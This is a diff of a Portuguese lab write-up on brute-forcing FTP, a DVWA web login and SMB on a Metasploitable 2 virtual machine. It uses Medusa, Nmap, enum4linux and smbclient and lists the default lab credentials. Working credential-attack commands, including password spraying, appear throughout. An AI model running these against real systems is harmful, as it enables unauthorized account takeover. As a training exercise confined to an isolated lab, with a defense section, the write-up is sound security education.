@@ -22,15 +22,15 @@ Não use nada disso contra sistema, rede ou conta que não seja sua ou que você
 Usei duas máquinas virtuais no VirtualBox, as duas em **rede interna (host-only)**. Não deixei NAT nem bridge ligados de propósito, pra garantir que nada saísse pra internet.
 
 - **Kali Linux** — máquina de onde rodei o Medusa e o Nmap. No meu caso ficou com IP `192.168.56.10`.
-- **Metasploitable 2** — o alvo. Ficou com `192.168.56.20`. O DVWA já vem instalado dentro dele.
+- **Metasploitable 2** — o alvo. Ficou com `192.168.56.101`. O DVWA já vem instalado dentro dele.
 
 Pra confirmar os IPs usei `ip a` no Kali e `ifconfig` no Metasploitable (o login dele é `msfadmin` / `msfadmin`). Depois testei se as duas se enxergavam:
 
 ```bash
-ping -c 3 192.168.56.20
+ping -c 3 192.168.56.101
 ```
 
-O DVWA abre em `http://192.168.56.20/dvwa` (login `admin` / `password`). Nos primeiros testes deixei o nível de segurança dele em **low**.
+O DVWA abre em `http://192.168.56.101/dvwa` (login `admin` / `password`). Nos primeiros testes deixei o nível de segurança dele em **low**.
 
 ## Entendendo a força bruta
 
@@ -47,59 +47,89 @@ O Medusa é a ferramenta que amarra tudo isso: ele testa as combinações em par
 A primeira coisa foi olhar o que estava aberto no alvo, com o Nmap:
 
 ```bash
-nmap -p 21,80,139,445 -sV 192.168.56.20
+nmap -p 21,80,139,445 -sV 192.168.56.101
 ```
 
-Isso me mostrou o FTP na porta 21, o servidor web (DVWA) na 80 e o SMB nas portas 139/445 — exatamente os três serviços que eu queria testar.
+Isso me mostrou os serviços abertos no alvo — entre eles o SMB (portas 135/139/445), o servidor web do DVWA e o FTP.
+
+![Nmap mostrando os serviços abertos no alvo](images/01-nmap.png)
 
 As listas de usuário e senha que usei estão na pasta [`wordlists`](wordlists/). São listas curtas de propósito, com senhas fracas e padrão (as do próprio Metasploitable), só pra mostrar como senha ruim cai rápido.
 
 ## Cenário 1 — FTP
 
-Esse foi o mais direto. Rodei:
+Comecei confirmando que o FTP estava mesmo aberto:
 
 ```bash
-medusa -h 192.168.56.20 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp
+nmap -p 21 -sV 192.168.56.101
 ```
 
-As flags: `-h` é o alvo, `-U` a lista de usuários, `-P` a lista de senhas e `-M` o serviço. Quando o Medusa acha uma credencial válida, ele mostra `ACCOUNT FOUND`. Depois eu confirmei o acesso entrando de verdade no FTP:
+Era um **vsFTPd 2.3.4**:
+
+![Nmap na porta 21 mostrando o vsFTPd 2.3.4](images/06-ftp-nmap.png)
+
+Com isso, rodei o Medusa contra o serviço:
 
 ```bash
-ftp 192.168.56.20
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp
 ```
 
-(print em `images/01-ftp-medusa.png`)
+As flags: `-h` é o alvo, `-U` a lista de usuários, `-P` a lista de senhas e `-M` o serviço. Ele achou a conta `msfadmin` com a senha `msfadmin` — `ACCOUNT FOUND ... [SUCCESS]`:
+
+![Medusa encontrando a credencial do FTP](images/07-ftp-medusa.png)
+
+Pra confirmar que funcionava de verdade, entrei no FTP na mão:
+
+```bash
+ftp 192.168.56.101
+```
+
+O servidor aceitou o login com um `230 Login successful` — acesso liberado com uma senha fraquíssima:
+
+![Login no FTP bem-sucedido](images/08-ftp-login.png)
 
 ## Cenário 2 — formulário web (DVWA)
 
 Esse deu mais trabalho. Pra atacar um login web, o Medusa precisa saber a URL do formulário, os nomes dos campos, qual texto aparece quando a senha está errada e o cookie de sessão. O comando que funcionou pra mim ficou nessa linha:
 
 ```bash
-medusa -h 192.168.56.20 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M http \
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M http \
        -m DIR:/dvwa/vulnerabilities/brute/ \
        -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
        -m DENY-SIGNAL:"Username and/or password incorrect"
 ```
 
-Vale avisar que essa sintaxe muda conforme a versão do Medusa e a configuração do DVWA (cookie, token). Tive que ajustar até funcionar — e acho que essa parte de "quebrar a cabeça" foi onde eu mais aprendi.
+Vale avisar que essa sintaxe muda conforme a versão do Medusa e a configuração do DVWA (cookie, token). Tive que ajustar até funcionar — e acho que essa parte de "quebrar a cabeça" foi onde eu mais aprendi. No fim ele achou várias contas com senhas fracas, tipo `123456` e `password`.
 
-(print em `images/02-dvwa-bruteforce.png`)
+![Medusa rodando contra o formulário de login do DVWA](images/02-dvwa-bruteforce.png)
 
-## Cenário 3 — password spraying no SMB
+## Cenário 3 — enumeração e password spraying no SMB
 
-Aqui primeiro enumerei os usuários que existiam na máquina:
-
-```bash
-enum4linux -U 192.168.56.20
-```
-
-Com a lista de usuários em mãos, fiz o spraying: uma senha só, testada contra vários usuários. Repare que aqui o comando usa `-p` (senha única) no lugar de `-P` (lista) — é isso que caracteriza o spraying.
+Antes de testar senhas, olhei o que o SMB expunha. Com o `smbclient` dá pra listar os compartilhamentos:
 
 ```bash
-medusa -h 192.168.56.20 -U wordlists/usuarios.txt -p "senha123" -M smbnt
+smbclient -L //192.168.56.101 -U msfadmin
 ```
 
-(print em `images/03-smb-spraying.png`)
+![smbclient listando os compartilhamentos SMB](images/03-smb-enum-shares.png)
+
+E com o `enum4linux` peguei a lista de usuários da máquina:
+
+```bash
+enum4linux -U 192.168.56.101
+```
+
+![enum4linux listando os usuários da máquina](images/04-smb-enum-users.png)
+
+Com os usuários em mãos, fiz o password spraying: em vez de martelar uma conta com mil senhas, testei uma lista curta de senhas comuns contra vários usuários — assim é menos provável disparar um bloqueio por tentativas.
+
+```bash
+medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt -t 2
+```
+
+No meu lab a conta `msfadmin` caiu com a senha `msfadmin` (`ACCOUNT FOUND ... [SUCCESS (ADMIN$ - Access Allowed)]`).
+
+![Medusa encontrando a credencial via SMB](images/05-smb-spraying.png)
 
 ## A parte que mais importa: como se defender
 
